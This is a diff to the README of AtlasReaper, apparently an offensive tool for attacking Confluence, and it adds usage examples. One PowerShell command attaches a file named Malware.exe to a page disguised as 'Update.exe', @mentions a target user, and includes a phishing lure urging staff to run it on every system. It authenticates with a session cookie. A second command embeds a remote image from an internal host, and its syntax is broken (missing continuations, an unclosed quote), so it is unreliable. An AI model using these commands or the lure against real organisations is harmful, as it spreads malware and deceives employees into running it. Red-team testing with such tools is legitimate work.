@@ -45,6 +45,8 @@ AtlasReaper 1.0.0.0
 
 ## Attach
 
+The attach subcommand can be used to attach files to pages, and optionally provide a message for additional context.
+
 **Help**
 
 ```
@@ -79,7 +81,17 @@ AtlasReaper 1.0.0.0
 
 **Example**
 
+This example attaches `C:\Windows\Tasks\Malware.exe` to the page `2403824` and names the file `Update.exe`. The example will also @/mention the user with the `8930955` identifier, and adds the text (`-t/--text`) to provide context for the attachment.
+
 ```
+PS C:\> .\AtlasReaper.exe confluence attach `
+    -f "C:\Windows\Tasks\Malware.exe" `
+    -n Update.exe `
+    -p 2403824 `
+    --at 8930955 `
+    -t "I'm attaching the updater we need to run on each system to bring all systems in the environment into compliance." `
+    -u $URL `
+    -c $COOKIE
 ```
 
 ## Embed
@@ -113,6 +125,12 @@ AtlasReaper 1.0.0.0
 **Example**
 
 ```
+PS C:\> .\AtlasReaper.exe confluence embed `
+	-p 2403824
+	-l "http://jenkins.stricklandpropane.corp/logo.jpeg `
+	-m "Is this page out of date?"
+	-u $URL `
+	-c $COOKIE
 ```
 
 ## Link
